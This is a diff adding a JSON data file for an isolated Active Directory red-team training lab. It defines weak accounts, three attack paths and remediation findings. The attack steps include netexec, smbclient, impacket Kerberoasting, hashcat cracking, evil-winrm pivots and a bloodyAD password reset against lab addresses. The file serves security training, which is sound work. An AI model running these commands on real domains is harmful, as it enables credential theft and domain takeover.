@@ -1,0 +1,287 @@
+{
+  "project": {
+    "name": "Nexora Systems",
+    "subtitle": "Active Directory Red Team Simulation Lab",
+    "code": "PROJ-NEXO-260918",
+    "domain": "nexora.local",
+    "version": "2.0.0",
+    "audit_date": "2026-12-29",
+    "isolation_network": "nexora-isolated (internal-only, zero internet route)",
+    "license_status": "Pending maintainer approval (MIT / Apache-2.0 / GPL-3.0 / BSD-3)"
+  },
+  "kpis": {
+    "attack_paths": 3,
+    "users_count": 24,
+    "service_accounts": 3,
+    "admin_accounts": 2,
+    "security_groups": 7,
+    "organizational_units": 10,
+    "findings_count": 6,
+    "critical_findings": 2,
+    "high_findings": 3,
+    "medium_findings": 1,
+    "mitre_techniques": 7
+  },
+  "hardware_profiles": [
+    {
+      "id": "lite-8gb",
+      "name": "Lite Build (8 GB RAM)",
+      "ram_target": "8 GB host RAM",
+      "recommended_for": "Entry laptops / tight RAM",
+      "vms": [
+        { "name": "Nexora-DC01-Core", "role": "AD DS, DNS, GPO, Deploy$ Share, SPN", "os": "Windows Server 2022 Eval (Core)", "ram_mb": 2048, "cpus": 2, "disk_gb": 40 },
+        { "name": "Nexora-WS01", "role": "Combined HR/Dev workstation foothold", "os": "Windows 10/11 Enterprise Eval", "ram_mb": 2560, "cpus": 2, "disk_gb": 35 }
+      ]
+    },
+    {
+      "id": "lite-16gb",
+      "name": "Laptop Pro Build (16 GB RAM)",
+      "ram_target": "16 GB host RAM (Recommended)",
+      "recommended_for": "16 GB RAM laptops (full multi-server experience)",
+      "vms": [
+        { "name": "Nexora-DC01", "role": "Domain Controller (AD DS, DNS, GPO, Deploy$)", "os": "Windows Server 2022 Eval (Core/GUI)", "ram_mb": 2048, "cpus": 2, "disk_gb": 40 },
+        { "name": "Nexora-SRV-APP01", "role": "App/File Server (Unconstrained Delegation)", "os": "Windows Server 2022 Eval (Core)", "ram_mb": 2048, "cpus": 2, "disk_gb": 35 },
+        { "name": "Nexora-WS01", "role": "Workstation (HR/Dev foothold)", "os": "Windows 10/11 Enterprise Eval", "ram_mb": 2560, "cpus": 2, "disk_gb": 35 },
+        { "name": "Nexora-Kali", "role": "Isolated Attacker Box (optional vs host tools)", "os": "Kali Linux (free)", "ram_mb": 2048, "cpus": 2, "disk_gb": 30 }
+      ]
+    },
+    {
+      "id": "standard",
+      "name": "Standard Build (24+ GB RAM)",
+      "ram_target": "16–32 GB host RAM",
+      "recommended_for": "Desktops / high-RAM workstations",
+      "vms": [
+        { "name": "Nexora-DC01", "role": "Domain Controller (AD DS, DNS, GPO)", "os": "Windows Server 2022 Eval", "ram_mb": 2048, "cpus": 2, "disk_gb": 40 },
+        { "name": "Nexora-SRV-APP01", "role": "Internal App/File Server (Unconstrained Delegation)", "os": "Windows Server 2022 Eval", "ram_mb": 2048, "cpus": 2, "disk_gb": 35 },
+        { "name": "Nexora-WS-HR01", "role": "HR workstation (reused local admin)", "os": "Windows 10/11 Enterprise Eval", "ram_mb": 2048, "cpus": 2, "disk_gb": 30 },
+        { "name": "Nexora-WS-DEV01", "role": "Engineering workstation (reused local admin)", "os": "Windows 10/11 Enterprise Eval", "ram_mb": 2048, "cpus": 2, "disk_gb": 30 },
+        { "name": "Nexora-Kali", "role": "Enumeration & Attack Host", "os": "Kali Linux (free)", "ram_mb": 2048, "cpus": 2, "disk_gb": 30 }
+      ]
+    }
+  ],
+  "ad_structure": {
+    "ous": [
+      { "name": "CorpUsers", "parent": "DC=nexora,DC=local", "purpose": "Parent container OU for all business department users" },
+      { "name": "IT", "parent": "OU=CorpUsers", "users": 5, "purpose": "IT Support and Helpdesk personnel" },
+      { "name": "HR", "parent": "OU=CorpUsers", "users": 5, "purpose": "Human Resources standard users (Path A/B foothold)" },
+      { "name": "Finance", "parent": "OU=CorpUsers", "users": 5, "purpose": "Finance department share consumers" },
+      { "name": "Engineering", "parent": "OU=CorpUsers", "users": 5, "purpose": "Developers with app/source access" },
+      { "name": "Management", "parent": "OU=CorpUsers", "users": 4, "purpose": "Executive department users" },
+      { "name": "LabComputers", "parent": "DC=nexora,DC=local", "purpose": "Joined workstations (WS01 / WS-HR01 / WS-DEV01)" },
+      { "name": "Servers", "parent": "DC=nexora,DC=local", "purpose": "Member servers (SRV-APP01)" },
+      { "name": "Service Accounts", "parent": "DC=nexora,DC=local", "users": 3, "purpose": "SPN service accounts (svc_sql, svc_backup, svc_deploy)" },
+      { "name": "Administrative Accounts", "parent": "DC=nexora,DC=local", "users": 2, "purpose": "Privileged accounts (adm_breakglass, adm_srvops)" }
+    ],
+    "groups": [
+      { "name": "Domain Users", "scope": "Global", "risk": "Low", "purpose": "Default authenticated population (readable Deploy$ access in Path A)" },
+      { "name": "IT Support", "scope": "Global", "risk": "Medium", "purpose": "Workstation-level helpdesk rights" },
+      { "name": "Finance Team", "scope": "Global", "risk": "Low", "purpose": "Access to finance shares" },
+      { "name": "Developers", "scope": "Global", "risk": "Medium", "purpose": "Access to application server / source shares" },
+      { "name": "Server Operators", "scope": "Global", "risk": "High", "purpose": "Delegated local admin rights on SRV-APP01" },
+      { "name": "Helpdesk", "scope": "Global", "risk": "Critical", "purpose": "Over-broad GenericAll ACE over adm_srvops (Path C)" },
+      { "name": "Domain Admins", "scope": "Global", "risk": "Critical", "purpose": "Full domain control (break-glass admin only)" }
+    ],
+    "service_accounts": [
+      { "sam": "svc_sql", "spn": "MSSQLSvc/srv-app01.nexora.local:1433", "path": "B", "issue": "Weak crackable password (Kerberoasting target)" },
+      { "sam": "svc_backup", "spn": "BackupSvc/dc01.nexora.local:5000", "path": "B", "issue": "Shared weak lab password policy" },
+      { "sam": "svc_deploy", "spn": "HTTP/deploy.nexora.local", "path": "A", "issue": "Cleartext credentials stored in \\\\DC01\\Deploy$\\deploy.config" }
+    ],
+    "admin_accounts": [
+      { "sam": "adm_breakglass", "group": "Domain Admins", "purpose": "Break-glass domain administrator" },
+      { "sam": "adm_srvops", "group": "Server Operators", "purpose": "Delegated server operator (target of Path C GenericAll ACL)" }
+    ]
+  },
+  "attack_paths": [
+    {
+      "id": "A",
+      "title": "Credential Exposure & Privilege Chaining",
+      "difficulty": "Intermediate",
+      "foothold": "hr.ananya@nexora.local",
+      "objective": "DOMAIN ADMINS@NEXORA.LOCAL",
+      "hops": 6,
+      "mitre": ["T1087", "T1069", "T1552", "T1078", "T1021"],
+      "summary": "A low-privilege HR user discovers an SMB share (\\\\DC01\\Deploy$) readable by all Domain Users containing a cleartext deploy.config file with svc_deploy credentials. Because svc_deploy belongs to Server Operators, the attacker pivots to SRV-APP01 and leverages unconstrained delegation toward Domain Admin control.",
+      "steps": [
+        { "step": 1, "action": "Enumerate domain users, groups & SMB shares", "tool": "netexec / smbclient", "mitre": "T1087, T1069", "command": "netexec smb 10.10.20.10 -u hr.ananya -p '<LAB_PWD>' --shares" },
+        { "step": 2, "action": "Retrieve cleartext deploy.config from \\\\DC01\\Deploy$", "tool": "smbclient", "mitre": "T1552", "command": "smbclient //10.10.20.10/Deploy$ -U 'NEXORA\\hr.ananya' -c 'get deploy.config'" },
+        { "step": 3, "action": "Validate svc_deploy privileges & group membership", "tool": "bloodhound-python", "mitre": "T1069, T1078", "command": "bloodhound-python -u svc_deploy -p '<DEPLOY_PWD>' -d nexora.local -ns 10.10.20.10 -c All" },
+        { "step": 4, "action": "Pivot via WinRM to SRV-APP01 (Server Operators)", "tool": "evil-winrm", "mitre": "T1021", "command": "evil-winrm -i 10.10.20.20 -u svc_deploy -p '<DEPLOY_PWD>'" },
+        { "step": 5, "action": "Leverage unconstrained delegation context toward Domain Admins", "tool": "Lab Validation", "mitre": "T1078", "command": "Check TrustedForDelegation on SRV-APP01$ -> DA objective" }
+      ],
+      "chain": ["u_hr_ananya", "g_domain_users", "share_deploy", "u_svc_deploy", "g_server_ops", "c_srv_app01", "g_domain_admins"]
+    },
+    {
+      "id": "B",
+      "title": "Kerberoasting & Lateral Movement",
+      "difficulty": "Advanced",
+      "foothold": "hr.ananya@nexora.local",
+      "objective": "DOMAIN ADMINS@NEXORA.LOCAL",
+      "hops": 5,
+      "mitre": ["T1087", "T1069", "T1558.003", "T1078", "T1021"],
+      "summary": "Any authenticated domain user requests a Kerberos TGS service ticket for svc_sql (SPN MSSQLSvc/srv-app01.nexora.local:1433) and cracks the weak password offline. The attacker then authenticates via WinRM to SRV-APP01 and advances through the unconstrained delegation exposure path.",
+      "steps": [
+        { "step": 1, "action": "Discover SPN-registered service accounts", "tool": "impacket-GetUserSPNs", "mitre": "T1087", "command": "impacket-GetUserSPNs nexora.local/hr.ananya -dc-ip 10.10.20.10" },
+        { "step": 2, "action": "Request TGS ticket for svc_sql", "tool": "impacket-GetUserSPNs", "mitre": "T1558.003", "command": "impacket-GetUserSPNs nexora.local/hr.ananya -dc-ip 10.10.20.10 -request -outputfile svc_tgs.hashes" },
+        { "step": 3, "action": "Offline dictionary crack (lab-only wordlist)", "tool": "hashcat", "mitre": "T1558.003", "command": "hashcat -m 13100 svc_tgs.hashes /usr/share/wordlists/rockyou.txt" },
+        { "step": 4, "action": "Authenticate to SRV-APP01 via WinRM", "tool": "evil-winrm", "mitre": "T1021, T1078", "command": "evil-winrm -i 10.10.20.20 -u svc_sql -p '<CRACKED_LAB_PWD>'" },
+        { "step": 5, "action": "Identify delegated TGT exposure path to adm_breakglass / DA", "tool": "BloodHound / Lab Check", "mitre": "T1078", "command": "Trace SRV-APP01 unconstrained delegation to Domain Admins" }
+      ],
+      "chain": ["u_hr_ananya", "u_svc_sql", "g_server_ops", "c_srv_app01", "u_adm_breakglass", "g_domain_admins"]
+    },
+    {
+      "id": "C",
+      "title": "AD ACL Abuse (GenericAll) & Escalation",
+      "difficulty": "Expert",
+      "foothold": "it.priya@nexora.local",
+      "objective": "DOMAIN ADMINS@NEXORA.LOCAL",
+      "hops": 6,
+      "mitre": ["T1087", "T1069", "T1098", "T1078", "T1021"],
+      "summary": "Helpdesk member it.priya inherits an overly permissive GenericAll ACE over privileged account adm_srvops. Resetting adm_srvops's password grants Server Operators access to SRV-APP01, chaining into the Domain Admin exposure path.",
+      "steps": [
+        { "step": 1, "action": "Collect AD ACL graph with BloodHound", "tool": "bloodhound-python", "mitre": "T1069, T1087", "command": "bloodhound-python -u it.priya -p '<LAB_PWD>' -d nexora.local -ns 10.10.20.10 -c All" },
+        { "step": 2, "action": "Identify GenericAll ACE: Helpdesk -> adm_srvops", "tool": "BloodHound CE", "mitre": "T1098", "command": "Shortest Paths from Owned Principals -> Domain Admins" },
+        { "step": 3, "action": "Abuse GenericAll to reset adm_srvops password (lab only)", "tool": "bloodyAD", "mitre": "T1098", "command": "bloodyAD -d nexora.local -u it.priya -p '<LAB_PWD>' --host 10.10.20.10 set password adm_srvops '<NEW_LAB_PWD>'" },
+        { "step": 4, "action": "Authenticate as adm_srvops to SRV-APP01", "tool": "evil-winrm", "mitre": "T1021, T1078", "command": "evil-winrm -i 10.10.20.20 -u adm_srvops -p '<NEW_LAB_PWD>'" },
+        { "step": 5, "action": "Chain Server Operators + SRV-APP01 delegation to DA", "tool": "Lab Validation", "mitre": "T1078", "command": "Verify escalation path to Domain Admins objective" }
+      ],
+      "chain": ["u_it_priya", "g_helpdesk", "u_adm_srvops", "g_server_ops", "c_srv_app01", "u_adm_breakglass", "g_domain_admins"]
+    }
+  ],
+  "findings": [
+    {
+      "id": "NX-01",
+      "title": "Cleartext Service Account Credentials on Readable SMB Share",
+      "severity": "High",
+      "cvss": 8.1,
+      "category": "Credential Exposure",
+      "asset": "\\\\DC01\\Deploy$\\deploy.config (svc_deploy)",
+      "path": "A",
+      "mitre": "T1552",
+      "status": "Scripted & Model-Verified",
+      "description": "Domain Users have read permissions on the Deploy$ share containing plaintext svc_deploy credentials.",
+      "impact": "Immediate lateral compromise of a Server Operators account from any standard user workstation.",
+      "root_cause": "Missing secret management and overly permissive SMB share ACLs.",
+      "remediation": "Delete plaintext configs, restrict Deploy$ ACLs, rotate svc_deploy, and migrate to gMSA or a secrets vault.",
+      "priority": "P0",
+      "timeline": "0–7 days"
+    },
+    {
+      "id": "NX-02",
+      "title": "Kerberoastable SPN Service Account with Weak Password",
+      "severity": "High",
+      "cvss": 7.8,
+      "category": "Kerberos",
+      "asset": "svc_sql (MSSQLSvc/srv-app01.nexora.local:1433)",
+      "path": "B",
+      "mitre": "T1558.003",
+      "status": "Scripted & Model-Verified",
+      "description": "A user-backed service account with a registered SPN uses a short, dictionary-crackable password.",
+      "impact": "Any authenticated user can request a TGS ticket and recover credentials offline with zero lockout risk.",
+      "root_cause": "Human-chosen password without gMSA or AES-only enforcement.",
+      "remediation": "Convert svc_sql and svc_backup to Group Managed Service Accounts (gMSA) or 25+ char random passwords; enforce AES256-CTS.",
+      "priority": "P1",
+      "timeline": "7–30 days"
+    },
+    {
+      "id": "NX-03",
+      "title": "Over-Broad GenericAll ACL Delegation Over Privileged Account",
+      "severity": "Critical",
+      "cvss": 9.3,
+      "category": "Authorization / ACL",
+      "asset": "HELPDESK -> adm_srvops",
+      "path": "C",
+      "mitre": "T1098",
+      "status": "Scripted & Model-Verified",
+      "description": "The Helpdesk group holds GenericAll rights on adm_srvops, allowing silent password resets or shadow credentials.",
+      "impact": "Tier-1 helpdesk compromise escalates directly to privileged server operator control.",
+      "root_cause": "Delegation applied too broadly without separating standard users from privileged OUs.",
+      "remediation": "Remove GenericAll from Helpdesk, scope ForceChangePassword strictly to standard user OUs, and add admins to Protected Users.",
+      "priority": "P0",
+      "timeline": "0–7 days"
+    },
+    {
+      "id": "NX-04",
+      "title": "Unconstrained Kerberos Delegation Enabled on Member Server",
+      "severity": "Critical",
+      "cvss": 9.6,
+      "category": "AD Configuration",
+      "asset": "SRV-APP01.NEXORA.LOCAL",
+      "path": "A, B, C",
+      "mitre": "T1078, T1021",
+      "status": "Scripted & Model-Verified",
+      "description": "SRV-APP01 has TrustedForDelegation enabled, allowing TGT caching of inbound authenticating privileged users.",
+      "impact": "Compromising SRV-APP01 enables capture/reuse of high-privilege TGTs toward full Domain Admin compromise.",
+      "root_cause": "Legacy delegation setting used instead of Constrained or Resource-Based Constrained Delegation (RBCD).",
+      "remediation": "Disable unconstrained delegation immediately; restrict privileged logons using Tiered Administration and Protected Users.",
+      "priority": "P1",
+      "timeline": "7–30 days"
+    },
+    {
+      "id": "NX-05",
+      "title": "Reused Local Administrator Password Across Workstations",
+      "severity": "High",
+      "cvss": 7.5,
+      "category": "Lateral Movement",
+      "asset": "WS-HR01, WS-DEV01",
+      "path": "B",
+      "mitre": "T1021",
+      "status": "Documented in Lab Manual",
+      "description": "Identical local administrator credentials configured across multiple department workstations.",
+      "impact": "Enables effortless pass-the-hash lateral movement between endpoints once one workstation is compromised.",
+      "root_cause": "Absence of automated per-device local administrator password rotation.",
+      "remediation": "Deploy Windows LAPS (built into Windows Server/10/11) and block SMB/WinRM workstation-to-workstation traffic.",
+      "priority": "P2",
+      "timeline": "30–60 days"
+    },
+    {
+      "id": "NX-06",
+      "title": "PasswordNeverExpires Enabled on Service & Department Lab Accounts",
+      "severity": "Medium",
+      "cvss": 5.9,
+      "category": "Identity & Authentication",
+      "asset": "OU=CorpUsers, OU=Service Accounts",
+      "path": "A, B",
+      "mitre": "T1078",
+      "status": "Scripted & Model-Verified",
+      "description": "Lab accounts use non-expiring credentials, enlarging the exposure window for leaked or cracked passwords.",
+      "impact": "Compromised credentials remain valid indefinitely until manual rotation.",
+      "root_cause": "Lab provisioning convenience without lifecycle rotation controls.",
+      "remediation": "Enable periodic rotation policies, breached-password filtering, and gMSA auto-rotation for services.",
+      "priority": "P2",
+      "timeline": "30–60 days"
+    }
+  ],
+  "mitre_mapping": [
+    { "id": "T1087", "name": "Account Discovery", "tactic": "Discovery", "paths": ["A", "B", "C"], "asset": "24 users, 3 SPNs", "control": "LDAP query auditing & honey accounts" },
+    { "id": "T1069", "name": "Permission Groups Discovery", "tactic": "Discovery", "paths": ["A", "B", "C"], "asset": "Helpdesk, Server Operators", "control": "Periodic BloodHound defensive graph reviews" },
+    { "id": "T1552", "name": "Unsecured Credentials", "tactic": "Credential Access", "paths": ["A"], "asset": "\\\\DC01\\Deploy$\\deploy.config", "control": "Secret scanning, ACL tightening, vault/gMSA" },
+    { "id": "T1558.003", "name": "Kerberoasting", "tactic": "Credential Access", "paths": ["B"], "asset": "svc_sql SPN", "control": "gMSA, 25+ char passwords, Event 4769 RC4 alerts" },
+    { "id": "T1021", "name": "Remote Services (WinRM/SMB)", "tactic": "Lateral Movement", "paths": ["A", "B", "C"], "asset": "SRV-APP01, Workstations", "control": "Windows LAPS, Tier-0/1/2 segmentation" },
+    { "id": "T1098", "name": "Account Manipulation", "tactic": "Persistence / PrivEsc", "paths": ["C"], "asset": "GenericAll -> adm_srvops", "control": "Least-privilege ACL audits & Protected Users" },
+    { "id": "T1078", "name": "Valid Accounts", "tactic": "Defense Evasion / PrivEsc", "paths": ["A", "B", "C"], "asset": "svc_deploy, svc_sql, adm_srvops", "control": "MFA, JIT/PAM, disable unconstrained delegation" }
+  ],
+  "evidence_status": [
+    { "item": "PowerShell AD provisioning & lab automation (4 scripts)", "category": "Static Validation", "status": "VERIFIED", "detail": "AST syntax verified (0 errors); zero Invoke-Expression" },
+    { "item": "BloodHound JSON graph model & schema validation", "category": "Static Validation", "status": "VERIFIED", "detail": "Schema-valid JSON, 12 nodes, 17 edges, zero orphan references" },
+    { "item": "BFS Attack-Path Reachability (Paths A, B, C)", "category": "Simulated Testing", "status": "VERIFIED", "detail": "Path A: 6 hops, Path B: 5 hops, Path C: 6 hops -> Domain Admins" },
+    { "item": "Secret & sensitive-file security scan", "category": "Security Validation", "status": "VERIFIED", "detail": "0 real secrets, 0 keys, 0 VM dumps, 0 live tickets" },
+    { "item": "Docker Compose configuration validation", "category": "Container Validation", "status": "CHECKED", "detail": "Syntax checked; live daemon start requires Docker Desktop running" },
+    { "item": "Interactive Nginx Web Dashboard (15 modules)", "category": "App Validation", "status": "VERIFIED", "detail": "Real headless browser screenshots captured locally" },
+    { "item": "Live VirtualBox VM execution & SharpHound ZIP", "category": "Live Lab Testing", "status": "PENDING", "detail": "Requires VirtualBox + Windows Server/10 Eval ISOs on operator host" },
+    { "item": "Live Kerberoasting TGS hash & hashcat crack", "category": "Live Lab Testing", "status": "PENDING", "detail": "Not fabricated — run docs/installation guide on VirtualBox host" }
+  ],
+  "docs_index": [
+    { "title": "README (Repository Overview)", "path": "docs-content/README.md", "group": "Core" },
+    { "title": "Architecture & Audit Report", "path": "docs-content/AUDIT_REPORT.md", "group": "Security" },
+    { "title": "Lab Installation Manual", "path": "docs-content/LAB_MANUAL.md", "group": "Installation" },
+    { "title": "Attack Scenario Manual (A/B/C)", "path": "docs-content/ATTACK_SCENARIO_MANUAL.md", "group": "Operations" },
+    { "title": "MITRE ATT&CK Mapping", "path": "docs-content/MITRE_ATTACK_MAPPING.md", "group": "Security" },
+    { "title": "Testing & QA Methodology", "path": "docs-content/TESTING_GUIDE.md", "group": "Testing" },
+    { "title": "Security Policy (SECURITY.md)", "path": "docs-content/SECURITY.md", "group": "Security" }
+  ],
+  "reports_index": [
+    { "title": "Nexora AD Penetration Test Report (PDF)", "url": "reports/Nexora_AD_Pentest_Report.pdf", "type": "PDF", "size": "Client-ready report" },
+    { "title": "Model Verification Report (JSON)", "url": "data/model_verification.json", "type": "JSON", "size": "BFS reachability output" },
+    { "title": "BloodHound Graph Model (JSON)", "url": "data/bloodhound_model_nexora.json", "type": "JSON", "size": "12 nodes · 17 edges" }
+  ]
+}
